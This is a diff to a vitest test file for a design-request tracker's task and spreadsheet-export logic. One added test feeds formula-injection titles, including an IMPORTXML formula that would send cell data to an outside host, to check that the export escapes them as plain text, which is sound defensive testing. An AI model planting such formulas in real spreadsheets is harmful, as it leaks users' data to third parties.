@@ -2,7 +2,7 @@
 
 import { describe, expect, it } from "vitest";
 import { DESIGN_STEPS, designerLoads, sheetRows } from "../shared/designers";
-import { categoryForDivision, prokerStatusOf, requestTasks, summarize, type ProkerCategory } from "../shared/proker";
+import { categoryForDivision, picIds, prokerStatusOf, requestTasks, summarize, type ProkerCategory } from "../shared/proker";
 import type { RequestItem } from "../shared/types";
 
 const categories: ProkerCategory[] = ["Inti", "Entre", "Risdik", "Dewas", "Eksternal", "Internal"].map((label, i) => ({ id: `cat-${i}`, label, sort: i, active: true }));
@@ -61,6 +61,16 @@ describe("the queue in Tracker Proker", () => {
     expect(prokerStatusOf("in_review", 0)).toBe("in_progress");
     expect(prokerStatusOf("ready", 0)).toBe("done");
     expect(prokerStatusOf("cancelled", 0)).toBeNull();
+    // Nothing was designed for an upload-only request: it is done once posted.
+    expect(prokerStatusOf("ready", 0, "upload_only")).toBe("in_progress");
+    expect(prokerStatusOf("done", 0, "upload_only")).toBe("done");
+  });
+
+  it("keeps every designer of a big team as PIC", () => {
+    const team = ["a", "b", "c", "d"].map((id) => ({ id, name: id.toUpperCase() }));
+    const [task] = requestTasks([req({ designerId: "a", designerName: "A", designers: team })], categories, departments);
+    expect(picIds(task!)).toEqual(["a", "b", "c", "d"]);
+    expect(task).toMatchObject({ pic1Id: "a", pic3Id: "c", picLabel: "A, B, C, D" });
   });
 
   it("turns requests into read-only tasks with the designers as PICs", () => {
@@ -119,5 +129,17 @@ describe("Tracker Designer", () => {
       ["Desainer B", 0],
     ]);
     expect(sheetRows(loads)).toBe(["Desainer A", "Utama", "DCM-2612-001", "Satu dua", "Ekraf", "Feed carousel", "Sedang didesain", "2026-12-20", "https://drive.google.com/file/d/1x"].join("\t"));
+  });
+
+  it("copies a title that looks like a formula or opens a quote as plain text", () => {
+    const cell = (title: string) => sheetRows(designerLoads([req({ title, designerId: "a", designerName: "Desainer A" })], team, "2026-12-15").loads).split("\t")[3];
+    expect(cell('=IMPORTXML("https://example.com/?"&A1)')).toBe("'=IMPORTXML(\"https://example.com/?\"&A1)");
+    for (const t of ["+1", "-1", "@SUM(A1)", '"Halo', "\t=1+1", "\u200b=1+1"]) expect(cell(t)).toMatch(/^'/);
+    expect(cell("Poster = Lomba")).toBe("Poster = Lomba");
+  });
+
+  it("marks work left with someone who is no longer a DCM admin", () => {
+    const { loads } = designerLoads([req({ designerId: "gone", designerName: "" })], team, "2026-12-15");
+    expect(loads[0]).toMatchObject({ name: "Tanpa nama", hasAccount: false, former: true });
   });
 });
